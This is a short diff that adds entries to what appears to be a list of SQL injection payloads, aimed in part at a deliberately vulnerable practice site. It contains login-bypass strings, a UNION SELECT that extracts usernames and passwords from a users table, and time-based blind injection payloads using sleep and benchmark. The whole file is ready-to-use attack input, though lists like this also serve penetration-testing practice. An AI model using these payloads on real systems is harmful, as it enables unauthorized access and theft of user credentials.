@@ -4,4 +4,11 @@ admin' OR username LIKE 'a%' --
 ' or 1=1--
 admin' or '1'='1
 
+admin' UNION SELECT username, password FROM users --
+' OR sleep(5) --
+' OR benchmark(5000000,md5(1)) --
+' --
+username LIKE '%admin%'
+
+
 http://testphp.vulnweb.com/listproducts.php?cat=1
